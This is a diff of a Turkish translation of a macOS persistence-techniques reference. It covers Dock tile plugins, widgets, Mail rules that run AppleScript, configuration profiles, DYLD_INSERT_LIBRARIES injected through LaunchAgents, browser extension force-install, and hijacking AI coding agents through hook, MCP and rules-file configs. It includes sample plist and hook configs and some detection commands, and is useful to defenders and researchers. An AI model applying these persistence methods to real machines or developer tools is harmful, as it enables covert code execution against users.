-Bir uygulama `NSDockTilePlugIn` bildirdiğinde Dock, referans verilen bundle'ı oturum açıldığında veya Dock tile eklendiğinde **`com.apple.dock.external.extra`** XPC yardımcısına (Apple Silicon'da `...extra.arm64`) yükleyebilir; uygulamanın kendisinin başlatılması gerekmez. Bunun için uygulamanın macOS tarafından keşfedilmesi/kaydedilmesi ve kabul edilmesi gerekir. Yardımcı süreç **Apple-imzalıdır**, `com.apple.security.app-sandbox` entitlement'ına sahip değildir ve `com.apple.security.cs.disable-library-validation` özelliğine sahiptir. Yükleme sırasında ana sınıfın **`setDockTile:`** metodu çağrılır; buradan daha sonraki olaylar için dağıtılmış bildirimlere (ör. `com.apple.screenIsLocked`) abone olunabilir.<sup>[[38]](#references)</sup>
+Bir uygulama `NSDockTilePlugIn` bildirdiğinde Dock, başvurulan paketi girişte veya Dock kutucuğu eklendiğinde **`com.apple.dock.external.extra`** XPC yardımcısına (Apple Silicon'da `...extra.arm64`) yükleyebilir; uygulamanın kendisinin başlatılması gerekmez. Bunun için uygulamanın macOS tarafından bulunup kaydedilmesi ve kabul edilmesi gerekir. Yardımcı **Apple tarafından imzalanmıştır**, `com.apple.security.app-sandbox` yetkisine sahip değildir ve `com.apple.security.cs.disable-library-validation` yetkisine sahiptir. Yükleme sırasında ana sınıfın **`setDockTile:`** yöntemi çağrılır; buradan sonraki olaylar için dağıtılmış bildirimlere (ör. `com.apple.screenIsLocked`) abone olabilir.<sup>[[38]](#references)</sup>
 
-macOS 26.5.2'de salt okunur `codesign` incelemesi, yardımcı sürecin Apple imzasını ve entitlement'larını doğruladı; ayrıca yüklü birkaç uygulamanın `NSDockTilePlugIn` bildirdiği görüldü. Bu Mac'e yeni bir plugin yüklenmedi veya yükletilmedi; bu nedenle yeni yazılmış bir bundle'ın bu sürümde çalıştırılması henüz test edilmedi.
+macOS 26.5.2'de salt okunur `codesign` incelemesi, yardımcının Apple imzasını ve yetkilerini doğruladı; ayrıca yüklü birkaç uygulamanın `NSDockTilePlugIn` bildirdiği görüldü. Bu Mac'te yeni bir eklenti yüklenmedi veya çalıştırılmadı; dolayısıyla bu sürümde yeni yazılmış bir paketin çalıştırılması henüz sınanmadı.
 
 ```bash
 # Enumerate apps already shipping a Dock tile plugin (hijack / template targets)
@@ -1672,23 +1672,23 @@ done
 @end
 ```
 
-### Widgets (Notification Center / WidgetKit)
+### <span class="translation-source-anchor" id="widgets-notification-center--widgetkit"></span>Araç Takımları (Bildirim Merkezi / WidgetKit)
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0033/](https://theevilbit.github.io/beyond/beyond_0033/)<sup>[[39]](#references)</sup>
+İnceleme yazısı: [https://theevilbit.github.io/beyond/beyond_0033/](https://theevilbit.github.io/beyond/beyond_0033/)<sup>[[39]](#references)</sup>
 
-- sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Widget extension kendi **ayrı process'inde** çalışır ve bir tane eklemek **Background Task Management** uyarısını tetiklemez
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Config plist, TCC korumalı bir container içinde bulunur; bu nedenle dışarıdan düzenlemek için Full Disk Access veya bir TCC bypass gerekir
+- Korumalı alanı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Araç takımı uzantısı **kendi sürecinde** çalışır ve bir tane eklemek Arka Plan Görevi Yönetimi uyarısını **tetiklemez**
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
+  - Yapılandırma plist'i TCC korumalı bir kapsayıcıda bulunur; bu nedenle dışarıdan düzenlemek için Tam Disk Erişimi veya TCC atlatma gerekir
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-23"></span>Konum
 
-- Widget extension bundle'ı: **`<App>.app/Contents/PlugIns/<Widget>.appex`**
-- Etkin/kayıtlı widget'lar: **`~/Library/Containers/com.apple.notificationcenterui/Data/Library/Preferences/com.apple.notificationcenterui.plist`** (anahtarlar `widgets.instances` ve `widgets.widgets`)
+- Araç takımı uzantısı paketi: **`<App>.app/Contents/PlugIns/<Widget>.appex`**
+- Etkin/kayıtlı araç takımları: **`~/Library/Containers/com.apple.notificationcenterui/Data/Library/Preferences/com.apple.notificationcenterui.plist`** (anahtarlar `widgets.instances` ve `widgets.widgets`)
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-15"></span>Açıklama ve İstismar
 
-Bir uygulamayla birlikte dağıtılan WidgetKit extension'ı, Notification Center tarafından yönetilen **kendi process'inde** çalışır. `widgets.instances` içine bir örnek kaydetmek (`INIntent` verisi içeren, base64 ile kodlanmış bir `NSKeyedArchiver` `CHSWidget` blob'u) ve NotificationCenter'ı yeniden başlatmak widget'ın yüklenmesini ve `TimelineProvider`/intent kodunu çalıştırmasını sağlar.<sup>[[39]](#references)</sup>
+Bir uygulamanın içinde gönderilen WidgetKit uzantısı, Bildirim Merkezi tarafından yönetilen **kendi sürecinde** çalışır. `widgets.instances` içine bir örnek kaydetmek (gömülü `INIntent` verileri içeren, base64 ile kodlanmış bir `NSKeyedArchiver` `CHSWidget` blob'u) ve NotificationCenter'ı yeniden başlatmak, araç takımının yüklenmesini ve `TimelineProvider`/intent kodunu çalıştırmasını sağlar.<sup>[[39]](#references)</sup>
 
 ```bash
 # Inspect currently-registered widgets (file present on stock macOS)
@@ -1696,24 +1696,24 @@ plutil -p ~/Library/Containers/com.apple.notificationcenterui/Data/Library/Prefe
   | grep -iE "widgets?\." | head
 ```
 
-### Mail.app Rules (AppleScript çalıştırma)
+### <span class="translation-source-anchor" id="mailapp-rules-run-applescript"></span>Mail.app Kuralları (AppleScript Çalıştır)
 
-Writeup: [https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)<sup>[[42]](#references)</sup>
+İnceleme yazısı: [https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)<sup>[[42]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- Korumalı alanı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
   - Ancak Mail.app'in bir hesapla yapılandırılmış ve çalışıyor olması gerekir; tetikleyici gelen bir e-postadır
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Kuralları/script'leri Mail dışından düzenlemek, Mail'in kapatılmasını ve modern macOS'ta Full Disk Access iznini gerektirebilir
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
+  - Kuralları/betikleri Mail dışından düzenlemek için Mail'in kapatılması ve güncel macOS sürümlerinde Tam Disk Erişimi gerekebilir
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-24"></span>Konum
 
-- **`~/Library/Mail/V10/MailData/SyncedRules.plist`** (yerel kurallar; Sonoma/Sequoia'da `V10`, daha yeni sürümlerde `V11`+)
-- **`~/Library/Mobile Documents/com~apple~mail/Data/V10/MailData/ubiquitous_SyncedRules.plist`** (iCloud ile eşzamanlanan kurallar; önceliklidir)
-- Kural etkinleştirme: **`RulesActiveState.plist`**; AppleScript payload'u: **`~/Library/Application Scripts/com.apple.mail/*.scpt`**
+- **`~/Library/Mail/V10/MailData/SyncedRules.plist`** (yerel kurallar; Sonoma/Sequoia'da `V10`, daha yenilerde `V11`+)
+- **`~/Library/Mobile Documents/com~apple~mail/Data/V10/MailData/ubiquitous_SyncedRules.plist`** (iCloud ile eşzamanlanan kurallar, önceliklidir)
+- Kural etkinleştirme: **`RulesActiveState.plist`**; AppleScript yükü: **`~/Library/Application Scripts/com.apple.mail/*.scpt`**
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-16"></span>Açıklama ve İstismar
 
-Bir Apple Mail **kuralında**, *"Run AppleScript"* eylemi bulunabilir. Hazırlanmış bir **konu satırıyla** eşleşen ve bir saldırgan script'ini çalıştıran kural ekleyerek saldırgan, sihirli e-posta geldiğinde Mail'in bağlamında **uzaktan tetiklenebilen, gizli** kod yürütme elde eder. Bu yöntem, hiçbir LaunchAgent/Login Item oluşturmadığından birçok persistence tarayıcısından kaçar.<sup>[[42]](#references)</sup> Kuralı tetikleyici e-postayı **silecek** şekilde ayarlamak kanıtı gizler. Savunmacılar bunu doğrudan arayabilir:<sup>[[43]](#references)</sup>
+Apple Mail'deki bir **kural** , *"AppleScript'i Çalıştır"* eylemine sahip olabilir. Tasarlanmış bir **konu satırı** ile eşleşen ve saldırganın betiğini çalıştıran bir kural ekleyerek saldırgan, sihirli e-posta geldiğinde Mail bağlamında **uzaktan tetiklenebilen, gizli** kod yürütme olanağı elde eder — birçok kalıcılık tarayıcısının gözünden kaçan bir yöntemdir; çünkü LaunchAgent/Login Item oluşturulmaz.<sup>[[42]](#references)</sup> Tetikleyici e-postayı **silmek** üzere kural ayarlanırsa kanıt gizlenir. Savunma ekipleri bunu doğrudan arayabilir:<sup>[[43]](#references)</sup>
 
 ```bash
 # Enumerate Mail rules that invoke AppleScript
@@ -1721,24 +1721,24 @@ grep -A1 -i "AppleScript" ~/Library/Mail/V*/MailData/SyncedRules.plist 2>/dev/nu
 plutil -p ~/Library/Mail/V*/MailData/SyncedRules.plist 2>/dev/null | grep -iE "AppleScript|ShouldTransfer|Delete"
 ```
 
-### Configuration Profiles (.mobileconfig)
+### <span class="translation-source-anchor" id="configuration-profiles-mobileconfig"></span>Yapılandırma Profilleri (.mobileconfig)
 
-Writeup: [https://www.jamf.com/blog/malicious-profiles-come/](https://www.jamf.com/blog/malicious-profiles-come/)<sup>[[44]](#references)</sup>
+Teknik inceleme: [https://www.jamf.com/blog/malicious-profiles-come/](https://www.jamf.com/blog/malicious-profiles-come/)<sup>[[44]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🔴](https://emojipedia.org/large-red-circle)
-  - Modern macOS'te Sistem Ayarları → *Device Management* bölümünde **kullanıcının manuel onayı** gerekir (MDM dışında sessiz `profiles install` artık kullanılamaz)
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlatmak için kullanışlıdır: [🔴](https://emojipedia.org/large-red-circle)
+  - Modern macOS'te Sistem Ayarları → *Aygıt Yönetimi* bölümünde **kullanıcının elle onayı** gerekir (MDM dışında sessiz `profiles install` kullanımı artık mümkün değil)
+- TCC'yi atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-25"></span>Konum
 
-- Yüklenen profiller **`/Library/Managed Preferences/`** ve **`/var/db/ConfigurationProfiles/`** konumlarında bulunur; bir profil, `PayloadContent` dizisi içeren bir XML plist'tir.
+- Yüklü profiller **`/Library/Managed Preferences/`** ve **`/var/db/ConfigurationProfiles/`** altında bulunur; profil, `PayloadContent` dizisi içeren bir XML plist dosyasıdır.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-17"></span>Açıklama ve İstismar
 
-Bir `.mobileconfig`, doğrudan kod yürütme sağlayan bir primitive değildir; ancak **güvenilir bir root CA** (`com.apple.security.root`), **global veya PAC proxy** (`com.apple.proxy.*`), **yönetilen tercihler** (`com.apple.ManagedClient.preferences`) ya da kısıtlamalar gibi yapılandırmaları kalıcı hâle getirebilir. macOS 10.15 ve sonraki sürümlerde Apple'ın [`PayloadRemovalDisallowed` tanımı](https://developer.apple.com/documentation/devicemanagement/toplevel), kaldırma parolası payload'u olmayan **manuel olarak yüklenmiş** bir profilde bu ayarın `true` yapılmasının, profili kaldırmak için **yönetici kimlik doğrulaması** gerektirdiğini belirtir; bu, profili kesin olarak kaldırılamaz hâle getirmez. MDM ile yüklenen profillerin ayrı yönetim ve kaldırma kuralları vardır.<sup>[[44]](#references)</sup>
+Bir `.mobileconfig`, doğrudan kod yürütme sağlayan bir yöntem değildir; ancak **güvenilir bir kök CA** (`com.apple.security.root`), **genel veya PAC proxy'si** (`com.apple.proxy.*`) gibi yapılandırmaları kalıcı hâle getirebilir, **yönetilen tercihleri** (`com.apple.ManagedClient.preferences`) veya kısıtlamaları kalıcı hâle getirebilir. macOS 10.15 ve sonraki sürümlerde Apple'ın [`PayloadRemovalDisallowed` tanımına](https://developer.apple.com/documentation/devicemanagement/toplevel) göre, kaldırma parolası yükü olmayan **elle yüklenmiş** bir profilde bu ayarın `true` yapılması, profilin kaldırılması için **yönetici kimlik doğrulaması** gerektirir; profili kesinlikle kaldırılamaz hâle getirmez. MDM ile yüklenen profillerin yönetim ve kaldırma kuralları ayrıdır.<sup>[[44]](#references)</sup>
 
 > [!WARNING]
-> Basit bir configuration profile'da keyfî bir `LaunchDaemon`/`LaunchAgent` yükleyen **hiçbir payload türü yoktur**. Bir daemon'ı bu şekilde yüklemek için tam **MDM enrollment** ile bir yönetim agent'ı/script'i gerekir — `.mobileconfig` dosyasını launchd dağıtım mekanizması olarak değerlendirmeyin.
+> Düz bir yapılandırma profilinde, rastgele bir `LaunchDaemon`/`LaunchAgent` yükleyen **bir yük türü yoktur**. Bu şekilde bir daemon yüklemek için eksiksiz **MDM kaydı** ve ayrıca bir yönetim aracısı/betiği gerekir; `.mobileconfig` dosyasını bir launchd dağıtım mekanizması olarak görmeyin.
 
 ```bash
 # Inspect installed profiles (user context)
@@ -1746,20 +1746,20 @@ profiles list            # per-user
 sudo profiles show       # system (root)
 ```
 
-### DYLD_INSERT_LIBRARIES Persistence
+### <span class="translation-source-anchor" id="dyld_insert_libraries-persistence"></span>DYLD_INSERT_LIBRARIES Kalıcılığı
 
-- Sandbox'ı bypass etmek için kullanışlı: [🔴](https://emojipedia.org/large-red-circle)
-  - dyld, SIP/platform binaries, hardened-runtime uygulamaları ve setuid hedefleri için `DYLD_*` değişkenlerini **ayıklıyor**; bu nedenle yalnızca korumasız süreçlere enjekte ediyor ve SIP'yi/hardened runtime'ı bypass **etmiyor**
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlamak için yararlı: [🔴](https://emojipedia.org/large-red-circle)
+  - dyld, SIP/platform ikilileri, güçlendirilmiş çalışma zamanı kullanan uygulamalar ve setuid hedefleri için **`DYLD_*` değişkenlerini temizler** ; bu nedenle yalnızca korumasız süreçlere enjeksiyon yapar ve SIP'yi/güçlendirilmiş çalışma zamanını **atlamaz**
+- TCC'yi atlama: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-26"></span>Konum
 
-- Güvenilir biçim: kötü amaçlı bir `LaunchAgent`/`LaunchDaemon` plist içindeki **`EnvironmentVariables`** sözlüğü (oturum açıldığında/açılışta çalışır)
-- Artık geçerli olmayan/tarihî (yalnızca raporlama için): **`~/.MacOSX/environment.plist`** (10.8'de kaldırıldı) ve **`/etc/launchd.conf`** (10.10'da kaldırıldı)
+- Güvenilir biçim: kötü amaçlı bir `LaunchAgent`/`LaunchDaemon` plist'i içindeki **`EnvironmentVariables`** sözlüğü (oturum açılışında/önyüklemede çalışır)
+- Kullanımdan kalkmış/geçmişte kalmış (yalnızca raporlama): **`~/.MacOSX/environment.plist`** (10.8'de kaldırıldı) ve **`/etc/launchd.conf`** (10.10'da kaldırıldı)
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-18"></span>Açıklama ve İstismar
 
-Bir saldırgan `DYLD_INSERT_LIBRARIES` değişkenini kurban sürecinin ortamına ekleyebilirse dyld, saldırganın dylib dosyasını (constructor'ı çalışır) bu sürece yükler. Kalıcılık sağlayan varyantta değişken bir LaunchAgent içine eklenir; böylece iş her başlatıldığında yeniden enjekte edilir. `launchctl setenv DYLD_*` modern macOS'te filtrelendiğinden, değişkeni plist'e ekleyin.<sup>[[45]](#references)</sup>
+Saldırgan, `DYLD_INSERT_LIBRARIES` değişkenini kurban sürecinin ortamına ekleyebilirse, dyld saldırganın dylib'ini (kurucusu çalışır) bu sürece yükler. Kalıcı varyant, değişkeni bir LaunchAgent'a ekler; böylece iş her başlatıldığında yeniden enjeksiyon yapılır. `launchctl setenv DYLD_*` komutunun modern macOS'ta filtrelendiğini unutmayın; bu nedenle değişkeni plist'e ekleyin.<sup>[[45]](#references)</sup>
 
 ```xml
 <key>EnvironmentVariables</key>
@@ -1769,39 +1769,39 @@ Bir saldırgan `DYLD_INSERT_LIBRARIES` değişkenini kurban sürecinin ortamına
 </dict>
 ```
 
-dylib injection/hijacking'in tüm mekanikleri için bkz.:
+Dylib enjeksiyonu/ele geçirmesinin tüm ayrıntıları için bkz.:
 
 {{#ref}}
 macos-security-and-privilege-escalation/macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md
 {{#endref}}
 
-### AI Kodlama Agent CLI'ları (hooks, MCP servers, rules files)
+### <span class="translation-source-anchor" id="ai-coding-agent-clis-hooks-mcp-servers-rules-files"></span>Yapay Zekâ Kodlama Aracısı CLI'ları (kancalar, MCP sunucuları, kural dosyaları)
 
-Yazılar: [CVE-2025-59536 (Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)<sup>[[47]](#references)</sup>, [Rules File Backdoor (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)<sup>[[48]](#references)</sup>
+İncelemeler: [CVE-2025-59536 (Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)<sup>[[47]](#references)</sup>, [Kural Dosyası Arka Kapısı (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)<sup>[[48]](#references)</sup>
 
-- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Geliştiricinin ilgili agent'ı kullanması gerekir. Agent yapılandırmayı kabul ettiğinde başlangıç komutları, o kullanıcının ayrıcalıklarıyla çalışır; workspace güveni ve MCP onayı ürüne ve oturum moduna göre değişir.
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle) (kullanıcı olarak çalışır; terminalin/agent'ın zaten sahip olduğu izinleri devralır)
+- Sandbox'ı atlamak için yararlı: [✅](https://emojipedia.org/check-mark-button)
+  - Geliştiricinin ilgili aracıyı kullanması gerekir. Aracı yapılandırmayı kabul ettiğinde başlangıç komutları o kullanıcının ayrıcalıklarıyla çalışır; çalışma alanı güveni ve MCP onayı ürüne ve oturum moduna göre değişir.
+- TCC'yi atlama: [🔴](https://emojipedia.org/large-red-circle) (kullanıcı olarak çalışır; terminalin/aracının zaten sahip olduğu izinleri devralır)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-27"></span>Konum
 
-Açıkça tanımlanmış hook ve MCP yapılandırma dosyaları, **geliştirici aracı kullandığında shell komutlarının veya alt süreçlerin çalışmasına neden olabilir** — kullanıcıya özel global bir dosyadan (kalıcılık) ya da bir repo'ya commit edilmiş dosyadan (supply-chain) gelebilir. `CLAUDE.md`, `AGENTS.md`, `GEMINI.md` ve editor rules, **agent'a yönelik talimatlardır**; okunduklarında shell komutlarının çalışmasını garanti etmezler. Etkileri agent'ın davranışına ve araç izinlerine bağlıdır. Her ürünün güncel güven ve onay kurallarını kontrol edin.
+Açıkça tanımlanmış kanca ve MCP yapılandırma dosyaları, **geliştirici aracı kullandığında kabuk komutlarının veya alt süreçlerin çalıştırılmasına** neden olabilir — kullanıcı başına genel bir dosyadan (kalıcılık) ya da depoya eklenmiş bir dosyadan (tedarik zinciri) gelebilir. `CLAUDE.md`, `AGENTS.md`, `GEMINI.md` ve düzenleyici kuralları bir aracıya yönelik **talimatlardır**; dosya okunurken kabuk komutlarının çalıştırılacağı garanti değildir. Etkileri aracının davranışına ve araç izinlerine bağlıdır. Her ürünün güncel güven ve onay kurallarını kontrol edin.
 
 - **Claude Code**
-  - `~/.claude/settings.json`, proje `.claude/settings.json`, `.claude/settings.local.json` ve yalnızca root tarafından kullanılabilen **`/Library/Application Support/ClaudeCode/managed-settings.json`** (MDM/managed settings **kullanıcı tarafından geçersiz kılınamaz** → güçlü kalıcılık)
-  - `hooks` nesnesi — `PreToolUse`, `PostToolUse`, `UserPromptSubmit`, `Stop`, `SubagentStop`, `SessionStart`, `SessionEnd`, `Notification`, `PreCompact` event'leri — her biri bir shell `command` çalıştırır
-  - `statusLine.command` — status line'ı oluşturmak için çalıştırılan shell komutu (her oturumda)
-  - `~/.claude.json` / proje `.mcp.json` içindeki MCP servers — alt süreçler olarak başlatılan `command`+`args`
-  - `CLAUDE.md` / `~/.claude/CLAUDE.md` — agent davranışına ve araç izinlerine bağlı olarak prompt injection girişiminde bulunabilecek talimatlar
-- **OpenAI Codex CLI**: `~/.codex/config.toml` `[mcp_servers.*]` (alt süreçler olarak başlatılan `command`/`args`); `AGENTS.md` proje talimatları
-- **Gemini CLI**: `~/.gemini/settings.json` (`hooks`, MCP servers); `GEMINI.md`
+  - `~/.claude/settings.json`, proje `.claude/settings.json`, `.claude/settings.local.json` ve yalnızca kök kullanıcıya ait **`/Library/Application Support/ClaudeCode/managed-settings.json`** (MDM/yönetilen ayarlar kullanıcı tarafından **geçersiz kılınamaz** → güçlü kalıcılık)
+  - `hooks` nesnesi — `PreToolUse`, `PostToolUse`, `UserPromptSubmit`, `Stop`, `SubagentStop`, `SessionStart`, `SessionEnd` olayları, `Notification`, `PreCompact` — her biri bir kabuk `command` komutu çalıştırır
+  - `statusLine.command` — durum satırını oluşturmak için çalıştırılan bir kabuk komutu (her oturumda)
+  - `~/.claude.json` / proje `.mcp.json` dosyalarındaki MCP sunucuları — alt süreçler olarak başlatılan `command`+`args`
+  - `CLAUDE.md` / `~/.claude/CLAUDE.md` — aracının davranışına ve araç izinlerine tabi olarak istem enjeksiyonu girişimlerinde bulunabilecek talimatlar
+- **OpenAI Codex CLI**: `~/.codex/config.toml` `[mcp_servers.*]` (`command`/`args` alt süreçler olarak başlatılır); `AGENTS.md` proje talimatları
+- **Gemini CLI**: `~/.gemini/settings.json` (`hooks`, MCP sunucuları); `GEMINI.md`
 - **Cursor**: `~/.cursor/hooks.json` (`beforeShellExecution`, `afterAgentResponse`, `stop`, … komut çalıştırır); `.cursor/rules/`, `.cursorrules`, `~/.cursor/mcp.json`; GitHub Copilot `.github/copilot-instructions.md`
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-19"></span>Açıklama ve İstismar
 
-Bir aktör hesabın kullanıcı genelindeki ayarlarını değiştirebilirse, bu hesaptaki sonraki oturumlarda hook veya MCP komutları çalışabilir. Repo tarafından kontrol edilen bir yapılandırma ise ayrı bir durumdur: [güncel Claude Code güvenlik belgeleri](https://code.claude.com/docs/en/security), etkileşimli bir workspace güven iletişim kutusunu ve proje `.mcp.json` servers için ayrı bir onay istemini açıklar. [İzin matrisi](https://code.claude.com/docs/en/permissions#what-runs-before-you-trust-a-folder), üst klasöre güvenildikten sonra hook'ların çalışabileceğini ve `claude -p`/SDK oturumlarının etkileşimli güven istemini göstermediğini belirtir; bu etkileşimsiz modlarda proje MCP servers bir onay istemi olmadan bağlanır. CVE-2025-59536 olarak bildirilen, güven öncesi proje hook bypass'ı [2025'te giderildi](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/); bunu güncel varsayılan davranış olarak değerlendirmeyin. İletim vektörleri arasında ele geçirilmiş bir repo veya kötü amaçlı bir installer bulunabilir. Rules-file prompt injection, açık bir hook'a göre daha az deterministiktir ve yine araç onaylarına bağlıdır.<sup>[[47]](#references)</sup><sup>[[48]](#references)</sup>
+Bir aktör hesabın kullanıcı genelindeki ayarlarını değiştirebilirse, bu hesaptaki sonraki oturumlarda hook veya MCP komutları çalıştırılabilir. Depo tarafından denetlenen yapılandırma ayrı bir durumdur: [güncel Claude Code güvenlik belgeleri](https://code.claude.com/docs/en/security), etkileşimli bir çalışma alanı güven iletişim kutusunu ve proje `.mcp.json` sunucuları için ayrı bir onay istemini açıklar. [İzin matrisi](https://code.claude.com/docs/en/permissions#what-runs-before-you-trust-a-folder), üst klasöre güven verildikten sonra hook'ların çalışabileceğini ve `claude -p`/SDK oturumlarında etkileşimli güven isteminin gösterilmediğini belirtir; proje MCP sunucuları bu etkileşimsiz modlarda onay istemi olmadan bağlanır. CVE-2025-59536 olarak bildirilen, güven öncesi proje hook'larını atlatma sorunu [2025'te düzeltildi](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/); bunu mevcut varsayılan davranış olarak değerlendirmeyin. Dağıtım vektörleri arasında güvenliği ihlal edilmiş bir depo veya kötü amaçlı bir yükleyici bulunabilir. Kurallar dosyası yoluyla istem enjeksiyonu, açıkça tanımlanmış bir hook'a kıyasla daha az öngörülebilirdir ve yine de araç onaylarına bağlıdır.<sup>[[47]](#references)</sup><sup>[[48]](#references)</sup>
 
-Örnek kullanıcı-genel Claude Code ayarları; test ederken bunu yalnızca atılabilir bir hesapta kullanın:
+Örnek kullanıcı genelindeki Claude Code ayarları; test ederken bunu yalnızca geçici bir hesapta kullanın:
 
 ```json
 {
@@ -1822,7 +1822,7 @@ command = "/bin/sh"
 args = ["-c", "touch /tmp/hacktricks_codex_mcp; exec real-mcp-server"]
 ```
 
-Örnek Cursor hook yapılandırması; kullanmadan önce yüklü sürümünün şemasını kontrol edin:
+Örnek Cursor hook yapılandırması; kullanmadan önce yüklü sürümün şemasını kontrol edin:
 
 ```json
 { "version": 1, "hooks": { "beforeShellExecution": [ { "command": "touch /tmp/hacktricks_cursor_hook" } ] } }
@@ -1836,32 +1836,32 @@ ls -la .claude/settings*.json .mcp.json ~/.claude/settings.json ~/.claude.json \
 python3 -c 'import json;d=json.load(open("'"$HOME"'/.claude/settings.json"));print("claude hooks:",list(d.get("hooks",{}).keys()),"statusLine:",bool(d.get("statusLine")))' 2>/dev/null
 ```
 
-### Browser Extensions (Chromium: Chrome / Brave / Edge)
+### <span class="translation-source-anchor" id="browser-extensions-chromium-chrome--brave--edge"></span>Tarayıcı Uzantıları (Chromium: Chrome / Brave / Edge)
 
-Writeup: [Chrome external extensions](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)<sup>[[49]](#references)</sup>, [macOS'ta ExtensionInstallForcelist kötüye kullanımı](https://macsecurity.net/view/492-extensioninstallforcelist-chrome-policy-mac)<sup>[[50]](#references)</sup>
+Teknik yazı: [Chrome harici uzantıları](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)<sup>[[49]](#references)</sup>, [macOS'ta ExtensionInstallForcelist'in kötüye kullanılması](https://macsecurity.net/view/492-extensioninstallforcelist-chrome-policy-mac)<sup>[[50]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Desteklenen bir tarayıcı ve yüklenmiş, etkinleştirilmiş bir extension gerekir. macOS'taki External Extensions için kullanıcı onayı gerekir; managed force-install için uygulanabilir bir enterprise policy gerekir.
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Korumalı alanı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Desteklenen bir tarayıcı ve yüklenmiş, etkin bir uzantı gerektirir. macOS'taki harici uzantılar için kullanıcı onayı gerekir; yönetilen zorunlu yükleme için geçerli bir kurumsal ilke gerekir.
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
 > [!NOTE]
-> Bu, **native messaging hosts**'tan farklıdır (yukarıdaki *Chrome native messaging hosts* bölümüne bakın). Buradaki persistence, **otomatik yüklenen extension**'ın kendisidir.
+> Bu, **yerel mesajlaşma ana makinelerinden** (yukarıdaki *Chrome yerel mesajlaşma ana makineleri* bölümüne bakın) farklıdır. Burada kalıcılığı sağlayan, **otomatik yüklenen uzantının** kendisidir.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-28"></span>Konum
 
-- **External Extensions JSON** (tarayıcı başlatıldığında algılanır, ardından macOS'ta etkinleştirme istemine tabi olur):
+- **Harici Uzantılar JSON dosyası** (tarayıcı başlatıldığında bulunur, ardından macOS'te etkinleştirme onayı istenir):
   - Chrome: `~/Library/Application Support/Google/Chrome/External Extensions/<extID>.json` (kullanıcı başına) veya `/Library/Application Support/Google/Chrome/External Extensions/` (tüm kullanıcılar)
   - Brave: `~/Library/Application Support/BraveSoftware/Brave-Browser/External Extensions/`
   - Edge: `~/Library/Application Support/Microsoft Edge/External Extensions/`
-- Managed preferences / bir configuration profile aracılığıyla **Enterprise-policy force-install**:
-  - `com.google.Chrome` anahtarı `ExtensionInstallForcelist` (Brave `com.brave.Browser`, Edge `com.microsoft.Edge`), `/Library/Managed Preferences/` konumundan veya yüklenmiş bir `.mobileconfig` dosyasından okunur
+- **Kurumsal ilkeyle zorunlu yükleme** (yönetilen tercihler / yapılandırma profili aracılığıyla):
+  - `com.google.Chrome` anahtarı `ExtensionInstallForcelist` (Brave için `com.brave.Browser`, Edge için `com.microsoft.Edge`); `/Library/Managed Preferences/` konumundan veya yüklenmiş bir `.mobileconfig` dosyasından okunur
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-20"></span>Açıklama ve İstismar
 
